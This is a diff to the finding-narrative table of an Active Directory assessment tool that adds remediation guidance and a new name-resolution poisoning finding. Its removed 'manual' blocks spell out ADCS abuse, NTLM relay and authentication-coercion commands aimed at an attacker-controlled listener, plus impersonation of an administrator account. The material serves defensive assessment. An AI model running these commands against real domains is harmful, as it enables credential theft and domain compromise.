-            "nxc ldap {dc_ip} -u <user> -p <password> -M user-desc\n"
-            "# Reference: https://www.thehacker.recipes/ad/recon/ldap"
-        ),
         "remediation": (
             'Audit every account\'s description and info attribute for stored secrets with Get-ADUser -Filter {Description -like "*"} -Properties Description, info | Select-Object SamAccountName, Description, info, and review each result by hand for anything password-shaped.',
             "For every credential found, clear the attribute (Set-ADUser -Identity <account> -Clear Description, info) and rotate the exposed password immediately with Set-ADAccountPassword: the value must be treated as compromised, not merely hidden.",
             "Train administrators never to store passwords in directory attributes, and document an approved secrets store (a privileged-access or secrets-management system) as the only place service credentials belong.",
             "Where feasible, tighten read access on sensitive attributes: remove anonymous LDAP read (dsHeuristics), and review the default authenticated-users read ACL on accounts that carry sensitive descriptive data.",
             "Schedule the description/info audit to run on a recurring basis so a newly added secret is caught quickly, and alert on directory reads of these attributes via Event ID 4662 where object auditing is enabled.",
+        ),
+    },
+    "poisoncapturentlmv2crack": {
+        "short": (
+            "{target}'s authentication was captured by answering a name lookup broadcast "
+            "on the network segment, with no account."
+        ),
+        "long": (
+            "A host on the network segment asked the local network to resolve a name "
+            "through LLMNR, NBT-NS or mDNS, which accept an answer from any device. "
+            "Answering from the same segment made the host authenticate as {target}, and "
+            "the captured NetNTLMv2 response can be cracked offline into {target}'s "
+            "password. No account and no permission are needed, only a position on the "
+            "segment where the request was broadcast."
+        ),
+        "remediation": (
+            "Turn off LLMNR (Group Policy: Turn off multicast name resolution = Enabled) and "
+            "disable NetBIOS over TCP/IP and mDNS on every computer.",
+            "Rotate {target}'s password and give it a long passphrase that resists offline "
+            "cracking.",
+            "Requiring SMB signing stops a captured authentication from being relayed, but "
+            "not the capture or the offline cracking.",
         ),
     },
     "asreproasting": {
@@ -4610,8 +4669,8 @@ _NARRATIVE_OVERLAYS: dict[str, dict[str, Any]] = {
             "over {target_type} {target}. {acl_abuse_clause}"
         ),
         "remediation": (
-            "Remove the GenericAll ACE that {source} holds over {target}. Resolve the object's "
-            "distinguished name with `Get-ADObject -LDAPFilter '(sAMAccountName={target_identity})'`, list "
+            "Remove the GenericAll ACE that {source} holds over {target} (distinguished name "
+            "`{target_dn}`). List "
             'what {source} currently holds on it with `(Get-Acl "AD:\\{target_dn}").Access | '
             "Where-Object IdentityReference -like '*{source_identity}*'`, then delete those entries "
             'with `dsacls "{target_dn}" /R "{netbios_domain}\\{source_identity}"`. Before: the entry reads '
@@ -4637,8 +4696,8 @@ _NARRATIVE_OVERLAYS: dict[str, dict[str, Any]] = {
             "attributes of {target_type} {target}. {acl_abuse_clause}"
         ),
         "remediation": (
-            "Remove the GenericWrite ACE that {source} holds on {target}. Resolve the object's "
-            "distinguished name with `Get-ADObject -LDAPFilter '(sAMAccountName={target_identity})'`, list "
+            "Remove the GenericWrite ACE that {source} holds on {target} (distinguished name "
+            "`{target_dn}`). List "
             'what {source} currently holds on it with `(Get-Acl "AD:\\{target_dn}").Access | '
             "Where-Object IdentityReference -like '*{source_identity}*'`, then delete those entries "
             'with `dsacls "{target_dn}" /R "{netbios_domain}\\{source_identity}"`. Before: the entry reads '
@@ -4879,7 +4938,11 @@ _NARRATIVE_OVERLAYS: dict[str, dict[str, Any]] = {
         "remediation": (
             "Disable 'Enrollee supplies subject' on template {template}, or require manager approval for enrollment.",
             "Restrict enrollment permissions on {template} to authorized identities only.",
-            "Apply the KB5014754 enforcement mode on the CA to block weak SAN mapping.",
+            "Do not count on strong certificate binding to close this. KB5014754 Full "
+            "enforcement is a domain controller setting, and a request that supplies its "
+            "own subject can also carry the SID of the account it impersonates, which "
+            "satisfies strong binding. Keep Full enforcement on the domain controllers as "
+            "defence in depth, but only the template change above removes ESC1.",
         ),
     },
     "unconstraineddelegation": {
@@ -4939,12 +5002,19 @@ _NARRATIVE_OVERLAYS: dict[str, dict[str, Any]] = {
             "effective operator on {target} rather than the originating user."
         ),
         "remediation": (
-            "Disable operating-system command execution on the instance: "
-            "EXEC sp_configure 'xp_cmdshell', 0; RECONFIGURE.",
-            "Restrict sysadmin membership to the minimum set of accounts and run "
-            "the SQL Server service under a low-privilege account.",
-            "For linked servers, map the remote login to a least-privilege "
-            "account rather than a sysadmin login.",
+            "Close the way in: remove sysadmin from every login that does not "
+            "administer the server (audit sys.server_role_members), and for a "
+            "linked server map the remote login to an account that is not sysadmin.",
+            "Revoke EXECUTE on xp_cmdshell in the master database from every login "
+            "that does not administer the server, and remove the xp_cmdshell proxy "
+            "credential where present (EXEC sp_xp_cmdshell_proxy_account NULL;).",
+            "Disabling xp_cmdshell (EXEC sp_configure 'xp_cmdshell', 0; RECONFIGURE;) "
+            "does not stop a sysadmin, who can enable it again at will and cannot be "
+            "denied that setting. Keep it disabled as defense in depth, and alert on "
+            "its configuration change (SQL Server error-log message 15457) as a "
+            "detection signal.",
+            "Run the SQL Server service under a low-privilege account so a command "
+            "that does run reaches as little as possible.",
         ),
     },
     "adcsesc2": {
@@ -5074,9 +5144,12 @@ _NARRATIVE_OVERLAYS: dict[str, dict[str, Any]] = {
             "PKI administrators hold write access; use dsacls / Set-Acl to revoke "
             "GenericAll / GenericWrite / WriteDacl / WriteOwner from every other "
             "principal.",
-            "Review the NTAuth store with certutil -viewstore -enterprise NTAuth "
-            "and remove any CA certificate that should not be trusted for domain "
-            "authentication.",
+            "Review the NTAuthCertificates object in the forest Configuration "
+            "partition and remove from that object any CA certificate that should "
+            "not be trusted for domain authentication, then run certutil -pulse on "
+            "each domain controller. Deleting a certificate from a server's local "
+            "NTAuth copy leaves the object unchanged, and a domain controller keeps "
+            "trusting it until its own copy is refreshed.",
             "Set the owner of each PKI container (NTAuthStore, Root CA, AIA, "
             "Enterprise CA) to a Tier-0 group and treat these objects as part of "
             "the identity control plane.",
@@ -5211,35 +5284,6 @@ _NARRATIVE_OVERLAYS: dict[str, dict[str, Any]] = {
             "a certificate that a DC then maps to a privileged victim, "
             "authenticating as them and compromising {target}."
         ),
-        "manual": (
-            "# Enumerate ADCS and confirm the NO_SECURITY_EXTENSION template:\n"
-            "certipy find -u {executing_principal}@{domain} -p <password> -dc-ip {dc_ip} "
-            "-vulnerable -stdout\n"
-            "# With control of a victim UPN, enroll and authenticate as the victim:\n"
-            "certipy req -u {executing_principal}@{domain} -p <password> -dc-ip {dc_ip} "
-            "-ca <ca_name> -template {template}\n"
-            "certipy auth -pfx <victim>.pfx -dc-ip {dc_ip}"
-        ),
-        "verify_windows": (
-            "Confirm {template} sets CT_FLAG_NO_SECURITY_EXTENSION (0x80000 in "
-            "msPKI-Enrollment-Flag) and grants client authentication:\n"
-            "$cfg = (Get-ADRootDSE).configurationNamingContext\n"
-            "Get-ADObject -LDAPFilter '(cn={template})' -SearchBase "
-            '"CN=Certificate Templates,CN=Public Key Services,CN=Services,$cfg" '
-            "-Properties msPKI-Enrollment-Flag, pKIExtendedKeyUsage |\n"
-            "  Format-List cn, msPKI-Enrollment-Flag, pKIExtendedKeyUsage\n"
-            "# Confirm StrongCertificateBindingEnforcement is enforced on DCs "
-            "(KB5014754):\n"
-            "Get-ItemProperty 'HKLM:\\SYSTEM\\CurrentControlSet\\Services\\Kdc' "
-            "-Name StrongCertificateBindingEnforcement"
-        ),
-        "verify_linux": (
-            "Read-only ADCS enumeration; confirm {template} is flagged ESC9 (no "
-            "certificate requested):\n"
-            "certipy find -u <user>@{domain} -p <password> -dc-ip {dc_ip} "
-            "-vulnerable -stdout\n"
-            "# Reference: https://www.thehacker.recipes/ad/movement/adcs/certificate-templates"
-        ),
         "remediation": (
             "Clear the CT_FLAG_NO_SECURITY_EXTENSION flag on {template} so issued "
             "certificates carry the szOID_NTDS_CA_SECURITY_EXT SID extension and "
@@ -5273,32 +5317,6 @@ _NARRATIVE_OVERLAYS: dict[str, dict[str, Any]] = {
             "victim, authenticating as them and compromising {target}. ESC10 is "
             "the DC-side mapping analogue of ESC9's template-side flag."
         ),
-        "manual": (
-            "# Enumerate ADCS and DC mapping configuration:\n"
-            "certipy find -u {executing_principal}@{domain} -p <password> -dc-ip {dc_ip} "
-            "-vulnerable -stdout\n"
-            "# After setting the victim UPN, enroll and authenticate as the victim:\n"
-            "certipy req -u {executing_principal}@{domain} -p <password> -dc-ip {dc_ip} "
-            "-ca <ca_name> -template {template}\n"
-            "certipy auth -pfx <victim>.pfx -dc-ip {dc_ip}"
-        ),
-        "verify_windows": (
-            "Confirm the DC uses weak certificate mapping: the UPN mapping method "
-            "is enabled and strong binding is not enforced:\n"
-            "Get-ItemProperty 'HKLM:\\SYSTEM\\CurrentControlSet\\Services\\Kdc' "
-            "-Name StrongCertificateBindingEnforcement\n"
-            "Get-ItemProperty 'HKLM:\\SYSTEM\\CurrentControlSet\\Control\\"
-            "SecurityProviders\\SCHANNEL' -Name CertificateMappingMethods\n"
-            "# StrongCertificateBindingEnforcement should be 2 (Full); "
-            "CertificateMappingMethods should not enable weak UPN/email mapping."
-        ),
-        "verify_linux": (
-            "Read-only ADCS enumeration reports the DC mapping weakness (nothing "
-            "changed):\n"
-            "certipy find -u <user>@{domain} -p <password> -dc-ip {dc_ip} "
-            "-vulnerable -stdout\n"
-            "# Reference: https://www.thehacker.recipes/ad/movement/adcs/certificate-templates"
-        ),
         "remediation": (
             "Set StrongCertificateBindingEnforcement to 2 (Full enforcement) on "
             "all domain controllers per KB5014754 so certificate authentication "
@@ -5330,31 +5348,6 @@ _NARRATIVE_OVERLAYS: dict[str, dict[str, Any]] = {
             "replicates the directory: full domain compromise of {target}. The "
             "relay only needs any valid domain credential, so it is cross-forest "
             "capable."
-        ),
-        "manual": (
-            "# Confirm the CA RPC endpoint accepts unencrypted requests (ESC11):\n"
-            "certipy find -u <user>@{domain} -p <password> -dc-ip {dc_ip} "
-            "-vulnerable -stdout\n"
-            "# Relay coerced authentication to the CA RPC (ICPR) endpoint:\n"
-            "ntlmrelayx.py -t rpc://<ca_host> -rpc-mode ICPR -icpr-ca-name "
-            "<ca_name> -smb2support\n"
-            "coercer coerce -u <user> -p <password> -t {dc_ip} -l <attacker_ip>\n"
-            "certipy auth -pfx dc.pfx -dc-ip {dc_ip}"
-        ),
-        "verify_windows": (
-            "Confirm the CA enforces RPC encryption for enrollment requests: the "
-            "IF_ENFORCEENCRYPTICERTREQUEST interface flag should be set:\n"
-            "certutil -config '<ca_host>\\<ca_name>' -getreg CA\\InterfaceFlags |\n"
-            "  Select-String -Pattern 'ENFORCEENCRYPTICERTREQUEST'\n"
-            "# If the flag is absent, the ICPR endpoint accepts relayed, "
-            "unencrypted requests."
-        ),
-        "verify_linux": (
-            "Read-only ADCS enumeration reports the ICPR encryption state under "
-            "the CA (no relay performed):\n"
-            "certipy find -u <user>@{domain} -p <password> -dc-ip {dc_ip} "
-            "-vulnerable -stdout\n"
-            "# Reference: https://www.thehacker.recipes/ad/movement/adcs/unsigned-endpoints"
         ),
         "remediation": (
             "Enable RPC request encryption on the CA: set the "
@@ -5430,33 +5423,6 @@ _NARRATIVE_OVERLAYS: dict[str, dict[str, Any]] = {
             "{target}. The elevation lives only in that ticket, so it must be used "
             "directly rather than re-authenticating with the account's password."
         ),
-        "manual": (
-            "# Enumerate ADCS and confirm the OID-to-group link on the template:\n"
-            "certipy find -u {executing_principal}@{domain} -p <password> -dc-ip {dc_ip} "
-            "-vulnerable -stdout\n"
-            "# Enroll from the ESC13 template, then PKINIT to get a TGT carrying "
-            "the linked group SID:\n"
-            "certipy req -u {executing_principal}@{domain} -p <password> -dc-ip {dc_ip} "
-            "-ca <ca_name> -template {template}\n"
-            "certipy auth -pfx {executing_principal}.pfx -dc-ip {dc_ip}"
-        ),
-        "verify_windows": (
-            "Find issuance-policy OIDs that are linked to a group, then confirm "
-            "{template} references one:\n"
-            "$cfg = (Get-ADRootDSE).configurationNamingContext\n"
-            'Get-ADObject -SearchBase "CN=OID,CN=Public Key Services,CN=Services,'
-            "$cfg\" -LDAPFilter '(msDS-OIDToGroupLink=*)' -Properties "
-            "msPKI-Cert-Template-OID, msDS-OIDToGroupLink |\n"
-            "  Format-List cn, msPKI-Cert-Template-OID, msDS-OIDToGroupLink\n"
-            "# Then confirm {template}'s msPKI-Certificate-Policy references that OID."
-        ),
-        "verify_linux": (
-            "Read-only ADCS enumeration; confirm the OID-to-group linkage on "
-            "{template} (no certificate requested):\n"
-            "certipy find -u <user>@{domain} -p <password> -dc-ip {dc_ip} "
-            "-vulnerable -stdout\n"
-            "# Reference: https://www.thehacker.recipes/ad/movement/adcs/certificate-templates"
-        ),
         "remediation": (
             "Remove the msDS-OIDToGroupLink value from the issuance-policy OID "
             "object unless the group-membership-via-certificate behaviour is "
@@ -5490,33 +5456,6 @@ _NARRATIVE_OVERLAYS: dict[str, dict[str, Any]] = {
             "non-Tier-0 principal), obtains a certificate that a domain controller "
             "then maps to a privileged victim, authenticating as them and reaching "
             "{target}."
-        ),
-        "manual": (
-            "# Enumerate ADCS and confirm the SAN-mapping template + weak "
-            "altSecurityIdentities:\n"
-            "certipy find -u {executing_principal}@{domain} -p <password> -dc-ip {dc_ip} "
-            "-vulnerable -stdout\n"
-            "# Where the victim has (or can be given) a weak altSecurityIdentities "
-            "mapping, enroll and authenticate as the victim:\n"
-            "certipy req -u {executing_principal}@{domain} -p <password> -dc-ip {dc_ip} "
-            "-ca <ca_name> -template {template}\n"
-            "certipy auth -pfx {target_identity}.pfx -dc-ip {dc_ip}"
-        ),
-        "verify_windows": (
-            "List the accounts carrying an explicit certificate mapping and "
-            "check each value for a weak form:\n"
-            "Get-ADObject -LDAPFilter '(altSecurityIdentities=*)' -Properties "
-            "altSecurityIdentities |\n"
-            "  Format-List Name, altSecurityIdentities\n"
-            "# Weak forms (subject-only, issuer-subject, email) are exploitable; "
-            "only X509:<SKI> or the SID extension are strong."
-        ),
-        "verify_linux": (
-            "Read-only ADCS enumeration that lists the ESC14 exposure without "
-            "requesting a certificate:\n"
-            "certipy find -u <user>@{domain} -p <password> -dc-ip {dc_ip} "
-            "-vulnerable -stdout\n"
-            "# Reference: https://www.thehacker.recipes/ad/movement/adcs/certificate-templates"
         ),
         "remediation": (
             "Replace weak altSecurityIdentities mappings with a strong form "
@@ -5557,48 +5496,6 @@ _NARRATIVE_OVERLAYS: dict[str, dict[str, Any]] = {
             "victim from a client-authentication template, then authenticate that "
             "second certificate via PKINIT. Either route compromises {target}."
         ),
-        "manual": (
-            "# Enumerate ADCS and confirm the V1 enrollee-supplies-subject template:\n"
-            "certipy find -u {executing_principal}@{domain} -p <password> -dc-ip {dc_ip} "
-            "-vulnerable -stdout\n"
-            "# Method A (Schannel / Pass-the-Certificate): request a cert injecting a\n"
-            "# Client Authentication application policy + the victim's UPN, then bind\n"
-            "# to LDAPS with it and perform the LDAP takeover (e.g. grant DCSync):\n"
-            "certipy req -u {executing_principal}@{domain} -p <password> -dc-ip {dc_ip} "
-            "-ca <ca_name> -template {template} -upn administrator@{domain} "
-            "-application-policies 'Client Authentication'\n"
-            "passthecert.py -action modify_user -crt administrator.crt "
-            "-key administrator.key -domain {domain} -dc-ip {dc_ip} "
-            "-target administrator -elevate\n"
-            "# Method B (on-behalf-of enrollment agent): request an enrollment-agent\n"
-            "# cert, use it to enroll on behalf of the victim, then PKINIT:\n"
-            "certipy req -u {executing_principal}@{domain} -p <password> -dc-ip {dc_ip} "
-            "-ca <ca_name> -template {template} "
-            "-application-policies 'Certificate Request Agent'\n"
-            "certipy req -u {executing_principal}@{domain} -p <password> -dc-ip {dc_ip} "
-            "-ca <ca_name> -template User -on-behalf-of '{domain}\\administrator' "
-            "-pfx {executing_principal}.pfx\n"
-            "certipy auth -pfx administrator.pfx -dc-ip {dc_ip}"
-        ),
-        "verify_windows": (
-            "Confirm {template} is schema version 1 and allows the enrollee to "
-            "supply the subject:\n"
-            "$cfg = (Get-ADRootDSE).configurationNamingContext\n"
-            "Get-ADObject -LDAPFilter '(cn={template})' -SearchBase "
-            '"CN=Certificate Templates,CN=Public Key Services,CN=Services,$cfg" '
-            "-Properties msPKI-Template-Schema-Version, msPKI-Certificate-Name-Flag |\n"
-            "  Format-List cn, msPKI-Template-Schema-Version, "
-            "msPKI-Certificate-Name-Flag\n"
-            "# Schema-Version 1 plus the ENROLLEE_SUPPLIES_SUBJECT bit (0x1) is the "
-            "EKUwu condition."
-        ),
-        "verify_linux": (
-            "Read-only ADCS enumeration; confirm {template} is flagged ESC15 (no "
-            "certificate requested):\n"
-            "certipy find -u <user>@{domain} -p <password> -dc-ip {dc_ip} "
-            "-vulnerable -stdout\n"
-            "# Reference: https://www.thehacker.recipes/ad/movement/adcs/certificate-templates"
-        ),
         "remediation": (
             "Apply Microsoft's CVE-2024-49019 update on the CA so the CA ignores "
             "attacker-supplied application policies in requests.",
@@ -5631,33 +5528,6 @@ _NARRATIVE_OVERLAYS: dict[str, dict[str, Any]] = {
             "have it mapped to a privileged victim, authenticating as them and "
             "compromising {target}. ESC16 is ESC9 raised from template scope to "
             "CA scope."
-        ),
-        "manual": (
-            "# Enumerate ADCS; ESC16 is reported as a CA-wide missing SID "
-            "extension:\n"
-            "certipy find -u {executing_principal}@{domain} -p <password> -dc-ip {dc_ip} "
-            "-vulnerable -stdout\n"
-            "# With a controllable/weak-mapped victim, enroll and authenticate as "
-            "them:\n"
-            "certipy req -u {executing_principal}@{domain} -p <password> -dc-ip {dc_ip} "
-            "-ca <ca_name> -template {template}\n"
-            "certipy auth -pfx <victim>.pfx -dc-ip {dc_ip}"
-        ),
-        "verify_windows": (
-            "Confirm the CA suppresses the SID security extension: the OID "
-            "1.3.6.1.4.1.311.25.2 present in DisableExtensionList disables it (run "
-            "against the CA):\n"
-            "certutil -config '<ca_host>\\<ca_name>' -getreg "
-            "CA\\DisableExtensionList |\n"
-            "  Select-String -Pattern '1.3.6.1.4.1.311.25.2'\n"
-            "# A match means every issued certificate lacks the strong SID binding."
-        ),
-        "verify_linux": (
-            "Read-only ADCS enumeration reports the CA-wide missing SID extension "
-            "(no certificate requested):\n"
-            "certipy find -u <user>@{domain} -p <password> -dc-ip {dc_ip} "
-            "-vulnerable -stdout\n"
-            "# Reference: https://www.thehacker.recipes/ad/movement/adcs/certificate-authorities"
         ),
         "remediation": (
             "Re-enable the SID security extension on the CA by removing the OID "
@@ -5692,32 +5562,6 @@ _NARRATIVE_OVERLAYS: dict[str, dict[str, Any]] = {
             "pivoting toward {target}. Unlike the client-auth ESCs this is a "
             "server-identity abuse, so its impact is machine impersonation and "
             "credential interception rather than direct PKINIT logon."
-        ),
-        "manual": (
-            "# Enumerate ADCS and confirm the server-auth template is enrollable:\n"
-            "certipy find -u {executing_principal}@{domain} -p <password> -dc-ip {dc_ip} "
-            "-vulnerable -stdout\n"
-            "# Request a server-auth cert for a target service identity:\n"
-            "certipy req -u {executing_principal}@{domain} -p <password> -dc-ip {dc_ip} "
-            "-ca <ca_name> -template {template}\n"
-            "# The issued cert is then used to impersonate the service / stand up a "
-            "rogue TLS endpoint (out-of-band)."
-        ),
-        "verify_windows": (
-            "Confirm {template} grants Server Authentication and is enrollable by a "
-            "non-Tier-0 principal with subject control:\n"
-            "certutil -v -template {template} |\n"
-            "  Select-String -Pattern 'Server Authentication', "
-            "'1.3.6.1.5.5.7.3.1', 'ENROLLEE_SUPPLIES_SUBJECT', "
-            "'msPKI-Enrollment-Flag'\n"
-            "# Then review the template enrollment ACL for over-broad rights."
-        ),
-        "verify_linux": (
-            "Read-only ADCS enumeration; confirm {template} exposes a server-auth "
-            "enrollment surface (no certificate requested):\n"
-            "certipy find -u <user>@{domain} -p <password> -dc-ip {dc_ip} "
-            "-vulnerable -stdout\n"
-            "# Reference: https://www.thehacker.recipes/ad/movement/adcs/certificate-templates"
         ),
         "remediation": (
             "Restrict enrollment on Server Authentication templates such as "
@@ -5761,34 +5605,6 @@ _NARRATIVE_OVERLAYS: dict[str, dict[str, Any]] = {
             "this exposure from read-only configuration and patch-level analysis "
             "and does not request a certificate or change the environment."
         ),
-        "manual": (
-            "# Read-only confirmation: check the CA policy flag and host patch "
-            "level (no certificate requested):\n"
-            "certutil -getreg policy\\EditFlags   # look for "
-            "EDITF_ENABLECHASECLIENTDC\n"
-            "# Exploitation (deferred, lab-only) injects the cdc / rmd request "
-            "attributes so the CA chases an attacker host acting as a DC, then "
-            "PKINIT -> DCSync. Public proof-of-concept and research:\n"
-            "#   python3 certighost_poc.py -u <user>@example.local -p '<password>' "
-            "-dc-ip {dc_ip} -ca '<ca_name>' -rogue-dc <attacker_host>\n"
-            "# Reference: https://kudelskisecurity.com/research/certighost"
-        ),
-        "verify_windows": (
-            "Confirm the certificate authority has the chase fallback enabled and "
-            "whether its host carries the July 2026 update. Run on or against the "
-            "CA host:\n"
-            "certutil -getreg policy\\EditFlags   # EDITF_ENABLECHASECLIENTDC "
-            "present means the fallback is on\n"
-            "Get-HotFix | Sort-Object InstalledOn -Descending | "
-            "Select-Object -First 5"
-        ),
-        "verify_linux": (
-            "Read-only ADCS enumeration that reads the CA EditFlags (no "
-            "certificate requested):\n"
-            "certipy find -u <user>@example.local -p <password> -dc-ip {dc_ip} "
-            "-stdout\n"
-            "# Reference: https://kudelskisecurity.com/research/certighost"
-        ),
         "remediation": (
             "Apply the July 2026 Microsoft security update on the certificate "
             "authority host so the chase path validates that the supplied host is "
@@ -5828,33 +5644,6 @@ _NARRATIVE_OVERLAYS: dict[str, dict[str, Any]] = {
             "victim, most damagingly a domain controller, turning a coercion "
             "primitive into domain compromise."
         ),
-        "manual": (
-            "# Coerce the target over MS-EFSRPC to authenticate to your listener:\n"
-            "coercer coerce -u <user> -p <password> -t {target_hostname} -l <attacker_ip> "
-            "--filter-method-name EfsRpc\n"
-            "#   (or the standalone PoC)  petitpotam.py -u <user> -p <password> "
-            "<attacker_ip> {target}\n"
-            "# Pair with a relay to ADCS web enrollment (ESC8) to obtain a cert as "
-            "the victim machine:\n"
-            "ntlmrelayx.py -t http://<ca_host>/certsrv/certfnsh.asp -smb2support "
-            "--adcs --template DomainController"
-        ),
-        "verify_windows": (
-            "Confirm the EFS RPC service is reachable and whether the coercion "
-            "patch (KB5005413 guidance) and NTLM relay mitigations are in place. "
-            "Check the EFS service state and that the RPC filter is deployed:\n"
-            "Get-Service EFS\n"
-            "netsh rpc filter show filter\n"
-            "# Confirm SMB signing / LDAP channel binding so relayed "
-            "authentication is rejected:\n"
-            "Get-SmbServerConfiguration | Select-Object RequireSecuritySignature"
-        ),
-        "verify_linux": (
-            "Enumerate the coercion methods the target still exposes (a dry-run "
-            "that does not complete a relay):\n"
-            "coercer scan -u <user> -p <password> -t {target_hostname} -l <attacker_ip>\n"
-            "# Reference: https://www.thehacker.recipes/ad/movement/mitm-and-coerced-authentications/ms-efsr"
-        ),
         "remediation": (
             "Apply the current Windows updates that address EFSRPC coercion and "
             "follow Microsoft's guidance in KB5005413 to protect against NTLM "
@@ -5889,31 +5678,6 @@ _NARRATIVE_OVERLAYS: dict[str, dict[str, Any]] = {
             "LDAP to configure resource-based constrained delegation) to escalate "
             "toward {target}."
         ),
-        "manual": (
-            "# Coerce the target's Print Spooler to authenticate to your listener:\n"
-            "coercer coerce -u <user> -p <password> -t {target_hostname} -l <attacker_ip> "
-            "--filter-method-name RpcRemoteFindFirstPrinterChangeNotification\n"
-            "#   (or the standalone PoC)  printerbug.py "
-            "'{domain}/<user>:<password>@{target_hostname}' <attacker_ip>\n"
-            "# Pair with a relay (e.g. to ADCS web enrollment, ESC8):\n"
-            "ntlmrelayx.py -t http://<ca_host>/certsrv/certfnsh.asp -smb2support "
-            "--adcs --template DomainController"
-        ),
-        "verify_windows": (
-            "Confirm whether the Print Spooler service is running on the target "
-            "(the coercion prerequisite):\n"
-            "Get-Service Spooler\n"
-            "Get-CimInstance Win32_Service -Filter \"Name='Spooler'\" |\n"
-            "  Select-Object Name, State, StartMode\n"
-            "# On domain controllers and servers that do not print, the spooler "
-            "should be disabled."
-        ),
-        "verify_linux": (
-            "Enumerate whether the target still exposes the spooler coercion "
-            "method (dry run, no relay):\n"
-            "coercer scan -u <user> -p <password> -t {target_hostname} -l <attacker_ip>\n"
-            "# Reference: https://www.thehacker.recipes/ad/movement/mitm-and-coerced-authentications/ms-rprn"
-        ),
         "remediation": (
             "Disable the Print Spooler service on every server that does not need "
             "to print, especially domain controllers: Set-Service -Name Spooler "
@@ -5945,30 +5709,6 @@ _NARRATIVE_OVERLAYS: dict[str, dict[str, Any]] = {
             "toward {target}. DFSCoerce is valuable because the DFSNM service runs "
             "on domain controllers by default and, unlike the spooler, cannot "
             "simply be disabled without breaking DFS."
-        ),
-        "manual": (
-            "# Coerce the target over MS-DFSNM to authenticate to your listener:\n"
-            "coercer coerce -u <user> -p <password> -t {target_hostname} -l <attacker_ip> "
-            "--filter-method-name NetrDfs\n"
-            "#   (or the standalone PoC)  dfscoerce.py -u <user> -p <password> "
-            "-d {domain} <attacker_ip> {target}\n"
-            "# Pair with a relay (e.g. to ADCS web enrollment, ESC8):\n"
-            "ntlmrelayx.py -t http://<ca_host>/certsrv/certfnsh.asp -smb2support "
-            "--adcs --template DomainController"
-        ),
-        "verify_windows": (
-            "Confirm the DFS Namespace service is present on the target (the "
-            "coercion surface) and that relay mitigations are enforced:\n"
-            "Get-Service Dfs\n"
-            "Get-SmbServerConfiguration | Select-Object RequireSecuritySignature\n"
-            "# The DFSNM interface cannot simply be disabled on a DC, so the "
-            "defence is to block the relay, not the coercion."
-        ),
-        "verify_linux": (
-            "Enumerate whether the target still exposes the DFSNM coercion methods "
-            "(dry run, no relay):\n"
-            "coercer scan -u <user> -p <password> -t {target_hostname} -l <attacker_ip>\n"
-            "# Reference: https://www.thehacker.recipes/ad/movement/mitm-and-coerced-authentications/ms-dfsnm"
         ),
         "remediation": (
             "Because the DFS Namespace service cannot be disabled on a domain "
@@ -6004,35 +5744,6 @@ _NARRATIVE_OVERLAYS: dict[str, dict[str, Any]] = {
             "the DC machine account and permits directory replication: a direct "
             "path to compromise of {target}. The relay needs only a valid domain "
             "identity, so it is cross-forest capable."
-        ),
-        "manual": (
-            "# 1) Start the relay to the CA's enrollment endpoint, requesting a DC "
-            "template:\n"
-            "ntlmrelayx.py -t http://<ca_host>/certsrv/certfnsh.asp -smb2support "
-            "--adcs --template DomainController\n"
-            "# 2) Coerce the target (any of EFSRPC / RPRN / DFSNM) to auth to the "
-            "relay:\n"
-            "coercer coerce -u <user> -p <password> -t {target_hostname} -l <attacker_ip>\n"
-            "# 3) Authenticate with the issued certificate to recover a TGT / NT "
-            "hash:\n"
-            "certipy auth -pfx dc.pfx -dc-ip {dc_ip}"
-        ),
-        "verify_windows": (
-            "Confirm both halves: the CA offers a relay-able enrollment endpoint "
-            "AND the coercion surface is reachable. For the CA:\n"
-            "Get-WindowsFeature ADCS-Web-Enrollment, ADCS-Enroll-Web-Svc\n"
-            "Get-WebBinding | Where-Object { $_.protocol -eq 'http' }\n"
-            "# For the relay defence, confirm SMB signing and LDAP channel binding "
-            "are enforced:\n"
-            "Get-SmbServerConfiguration | Select-Object RequireSecuritySignature"
-        ),
-        "verify_linux": (
-            "Enumerate the CA enrollment endpoints and the target's coercion "
-            "methods (read-only, no relay completed):\n"
-            "certipy find -u <user>@{domain} -p <password> -dc-ip {dc_ip} "
-            "-vulnerable -stdout\n"
-            "coercer scan -u <user> -p <password> -t {target_hostname} -l <attacker_ip>\n"
-            "# Reference: https://www.thehacker.recipes/ad/movement/adcs/unsigned-endpoints"
         ),
         "remediation": (
             "Close the relay target: remove ADCS HTTP web enrollment, require "
@@ -6070,30 +5781,6 @@ _NARRATIVE_OVERLAYS: dict[str, dict[str, Any]] = {
             "can break authentication domain-wide if not carefully restored, so "
             "ADscan reports the exposure but does not execute the reset."
         ),
-        "manual": (
-            "# Non-destructive detection only (does NOT reset the password):\n"
-            "nxc smb {target_hostname} -u '' -p '' -M zerologon\n"
-            "#   (or the checker PoC)  zerologon_tester.py <dc_netbios_name> "
-            "{target}\n"
-            "# Weaponised exploitation resets the DC machine password and is "
-            "destructive; coordinate with the client before running any such tool."
-        ),
-        "verify_windows": (
-            "Confirm the domain controllers have the CVE-2020-1472 patch and are in "
-            "enforcement mode. Check the patch level and that Netlogon secure-"
-            "channel enforcement is on:\n"
-            "Get-HotFix | Where-Object { $_.HotFixID -in "
-            "'KB4557222','KB4565349','KB4565351' }\n"
-            "Get-ItemProperty 'HKLM:\\SYSTEM\\CurrentControlSet\\Services\\Netlogon"
-            "\\Parameters' -Name FullSecureChannelProtection -ErrorAction "
-            "SilentlyContinue"
-        ),
-        "verify_linux": (
-            "Run the non-destructive Zerologon check (it does NOT change the "
-            "machine password):\n"
-            "nxc smb {target_hostname} -u '' -p '' -M zerologon\n"
-            "# Reference: https://www.thehacker.recipes/ad/movement/netlogon/zerologon"
-        ),
         "remediation": (
             "Apply the August 2020 (and later) cumulative updates on every domain "
             "controller so CVE-2020-1472 is fixed, then confirm they are running.",
@@ -6130,37 +5817,13 @@ _NARRATIVE_OVERLAYS: dict[str, dict[str, Any]] = {
             "technique manipulates and deletes domain accounts, ADscan reports the "
             "exposure but does not execute it."
         ),
-        "manual": (
-            "# Detect the MachineAccountQuota and patch prerequisites "
-            "(non-destructive):\n"
-            "nxc ldap {dc_ip} -u <user> -p <password> -M maq\n"
-            "# Weaponised exploitation (creates + renames + deletes a machine "
-            "account; coordinate with the client first):\n"
-            "impacket-getST -spn 'cifs/{target_hostname}' -impersonate administrator "
-            "-dc-ip {dc_ip} '{domain}/<new_machine>$:<machine_pass>'"
-        ),
-        "verify_windows": (
-            "Confirm the patch is present and the machine-account quota is not "
-            "wide open. Check the two CVE patches and the quota:\n"
-            "Get-HotFix | Where-Object { $_.InstalledOn -ge (Get-Date "
-            "'2021-11-09') }\n"
